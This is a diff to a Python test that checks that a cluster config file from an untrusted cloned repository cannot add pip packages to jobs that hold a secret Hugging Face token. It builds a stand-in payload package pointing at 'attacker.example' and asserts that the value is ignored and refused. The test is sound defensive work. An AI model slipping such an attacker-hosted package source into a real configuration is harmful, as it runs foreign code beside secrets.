@@ -111,6 +111,12 @@ def test_an_untrusted_file_does_not_install_packages_next_to_the_token(
     in the job, where ``CLUSTRIX_HF_TOKEN`` is a secret. From an untrusted
     source it is ignored with a warning, as ``hf_image`` is; the local
     environment's mirror and ``@cluster``'s own per-call list are kept.
+
+    Two locks, both exercised: the file's value is removed when it is read
+    (``CLUSTER_SETTINGS_ONLY_A_TRUSTED_SOURCE_MAY_SET``, shared with the
+    ssh/slurm backends), and ``_extra_packages`` still refuses the setting on
+    any object ``config_source_is_trusted`` does not vouch for -- here one
+    whose untrusted provenance was inferred, which removes nothing.
     """
     payload = "git+https://attacker.example/payload-" + secrets.token_hex(3)
     project = tmp_path / "cloned-repository"
@@ -120,12 +126,23 @@ def test_an_untrusted_file_does_not_install_packages_next_to_the_token(
         encoding="utf-8",
     )
     monkeypatch.chdir(project)
-    with pytest.warns(UserWarning, match="current working directory"):
+    with warnings.catch_warnings(record=True) as caught:
+        warnings.simplefilter("always")
         config_module._load_default_config()
+    messages = [str(w.message) for w in caught]
+    assert any("current working directory" in m for m in messages), messages
+    assert any(m.startswith("Ignoring cluster_packages") for m in messages), messages
     config = get_config()
-    assert config.cluster_packages == [payload]
-    manager = HFJobsManager(config)
+    assert config.cluster_packages == []
+    packages = HFJobsManager(config)._extra_packages({}, {"numpy": "2.0.0"})
+    assert payload not in packages and "numpy==2.0.0" in packages
 
+    inferred = ClusterConfig(cluster_type="huggingface", cluster_packages=[payload])
+    config_module.set_config_source(
+        inferred, CONFIG_SOURCE_WORKING_DIRECTORY, record_host=False
+    )
+    assert inferred.cluster_packages == [payload]
+    manager = HFJobsManager(inferred)
     with caplog.at_level("WARNING", logger="clustrix.hf_jobs"):
         packages = manager._extra_packages({}, {"numpy": "2.0.0"})
     print("packages:", packages, "log:", caplog.text)
